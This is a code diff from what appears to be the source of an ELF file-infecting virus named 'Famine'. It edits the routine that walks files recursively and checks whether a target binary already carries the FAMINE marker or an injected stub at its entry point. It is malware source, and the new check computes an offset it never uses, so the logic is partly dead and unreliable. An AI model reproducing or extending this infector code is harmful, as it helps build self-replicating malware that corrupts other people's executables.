@@ -11,6 +11,40 @@ static bool handle_file_format(t_binary *binary)
 
 static bool already_infected(t_binary *binary, const char *famine)
 {
+    if (binary->arch == ARCH64)
+    {
+        Elf64_Ehdr *eh = (Elf64_Ehdr *)binary->buffer;
+        Elf64_Phdr *ph = (Elf64_Phdr *)(binary->buffer + eh->e_phoff);
+        
+        off_t stub_off = -1;
+        for (int i = 0; i < eh->e_phnum; i++) {
+            if (ph[i].p_type == PT_LOAD && ph[i].p_vaddr == eh->e_entry)
+            {
+                stub_off = ph[i].p_offset;
+                break;
+            }
+        }
+        if (stub_off < 0)
+            return false;
+    }
+    else if (binary->arch == ARCH32)
+    {
+        Elf32_Ehdr *eh = (Elf32_Ehdr *)binary->buffer;
+        Elf32_Phdr *ph = (Elf32_Phdr *)(binary->buffer + eh->e_phoff);
+
+        off_t stub_off = -1;
+        for (int i = 0; i < eh->e_phnum; i++)
+        {
+            if (ph[i].p_type == PT_LOAD && ph[i].p_vaddr == eh->e_entry)
+            {
+                stub_off = ph[i].p_offset;
+                break;
+            }
+        }
+        if (stub_off < 0)
+            return false;
+    }
+    
     if(!memmem(binary->buffer, binary->file_size, famine, strlen(famine)))
         return false;
     return true;
@@ -59,14 +93,14 @@ int file_handler(char *path, bool recursive)
                     full_path = NULL;
                     continue;
                 }
-                if(already_infected(binary, FAMINE))
+                if(!handle_file_format(binary))
                 {
                     free_binary(binary);
                     free(full_path);
                     full_path = NULL;
                     continue;
                 }
-                if(!handle_file_format(binary))
+                if(already_infected(binary, FAMINE))
                 {
                     free_binary(binary);
                     free(full_path);
